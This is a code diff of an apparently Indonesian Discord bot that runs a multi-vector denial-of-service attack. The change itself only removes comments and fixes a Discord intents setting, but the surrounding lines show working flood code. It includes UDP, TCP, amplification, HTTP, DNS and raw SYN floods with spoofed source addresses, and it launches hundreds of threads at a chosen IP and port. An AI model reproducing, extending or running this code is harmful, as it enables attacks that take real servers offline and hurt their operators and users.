@@ -74,8 +74,6 @@ dos_end_time = 0
 dos_ip = ""
 dos_port = 0
 
-# ============ CORE FLOOD WORKERS ============
-
 def udp_flood():
     global dos_stats
     while dos_running and not dos_abort and time.time() < dos_end_time:
@@ -135,7 +133,6 @@ def amp_flood(idx):
         except Exception:
             pass
 
-# ============ HTTP / L7 FLOOD ============
 def http_flood():
     global dos_stats
     paths = ["/", "/api", "/login", "/.env", "/admin", "/phpmyadmin", "/wp-admin", "/server-status"]
@@ -169,11 +166,9 @@ def http_flood():
         except Exception:
             pass
 
-# ============ RAW SOCKET SYN FLOOD (butuh root / CAP_NET_RAW) ============
 def raw_syn_flood():
     global dos_stats
     try:
-        # Cek apakah bisa buka raw socket (butuh root di Android/Linux)
         s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_TCP)
         s.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
     except PermissionError:
@@ -195,15 +190,13 @@ def raw_syn_flood():
 
     while dos_running and not dos_abort and time.time() < dos_end_time:
         try:
-            # Random source IP (spoofed)
             src_ip = f"{random.randint(1,254)}.{random.randint(1,254)}.{random.randint(1,254)}.{random.randint(1,254)}"
             src_port = random.randint(1024, 65535)
             seq = random.randint(1, 0xFFFFFFFF)
 
-            # IP header
             ip_ver_ihl = 0x45
             ip_tos = 0
-            ip_total_len = 40  # 20 IP + 20 TCP
+            ip_total_len = 40
             ip_id = random.randint(0, 65535)
             ip_flags_offset = 0
             ip_ttl = 64
@@ -224,13 +217,12 @@ def raw_syn_flood():
             ip_csum = checksum(ip_header)
             ip_header = ip_header[:10] + ip_csum.to_bytes(2, "big") + ip_header[12:]
 
-            # TCP header
             src_port_b = src_port.to_bytes(2, "big")
             dst_port_b = dos_port.to_bytes(2, "big")
             seq_b = seq.to_bytes(4, "big")
             ack_b = (0).to_bytes(4, "big")
             data_offset = (5 << 4)
-            flags = 0x02  # SYN
+            flags = 0x02
             window = 65535
             tcp_header = (
                 src_port_b + dst_port_b + seq_b + ack_b +
@@ -240,7 +232,6 @@ def raw_syn_flood():
                 (0).to_bytes(2, "big")
             )
 
-            # Pseudo header for checksum
             pseudo = (
                 src_ip_int.to_bytes(4, "big") +
                 dst_ip_int.to_bytes(4, "big") +
@@ -258,10 +249,8 @@ def raw_syn_flood():
         except Exception:
             pass
 
-# ============ DNS QUERY FLOOD (untuk server DNS) ============
 def dns_flood():
     global dos_stats
-    # DNS query packet (standard query, type A)
     qname = b"\x06google\x03com\x00"
     header = b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00"
     question = qname + b"\x00\x01\x00\x01"
@@ -279,7 +268,6 @@ def dns_flood():
         except Exception:
             pass
 
-# ============ START / STOP ============
 def start_dos(ip, port, duration_minutes, on_progress, on_finish, loop):
     global dos_running, dos_abort, dos_stats, dos_start_time, dos_end_time, dos_ip, dos_port
     if dos_running:
@@ -295,36 +283,21 @@ def start_dos(ip, port, duration_minutes, on_progress, on_finish, loop):
     dos_ip = ip
     dos_port = port
 
-    # ===== 100 UDP SA-MP (asli) =====
     for _ in range(100):
         threading.Thread(target=udp_flood, daemon=True).start()
-
-    # ===== 100 TCP SYN =====
     for _ in range(100):
         threading.Thread(target=tcp_flood, daemon=True).start()
-
-    # ===== 50 Amplification =====
     for i in range(50):
         threading.Thread(target=amp_flood, args=(i,), daemon=True).start()
-
-    # ===== 50 HTTP L7 flood (ke port 80) =====
     for _ in range(50):
         threading.Thread(target=http_flood, daemon=True).start()
-
-    # ===== 10 RAW SYN (spoofed IP, butuh root) =====
     for _ in range(10):
         threading.Thread(target=raw_syn_flood, daemon=True).start()
-
-    # ===== 20 DNS query flood (ke port 53) =====
     for _ in range(20):
         threading.Thread(target=dns_flood, daemon=True).start()
-
-    # ===== Alt-port TCP brute (25) =====
     alt_ports = [80, 443, 22, 23, 53, 8080, 3306, 445, 3389, 5900]
     for i in range(25):
         threading.Thread(target=tcp_flood, args=(alt_ports[i % len(alt_ports)],), daemon=True).start()
-
-    # Total: 100 + 100 + 50 + 50 + 10 + 20 + 25 = 355 thread
 
     async def progress_loop():
         while dos_running and not dos_abort and time.time() < dos_end_time:
@@ -348,7 +321,7 @@ def start_dos(ip, port, duration_minutes, on_progress, on_finish, loop):
 # ============ BOT ============
 intents = discord.Intents.default()
 intents.guilds = True
-intents.guild_members = True
+intents.members = True  # FIX: bukan guild_members
 intents.guild_messages = True
 intents.message_content = True
 
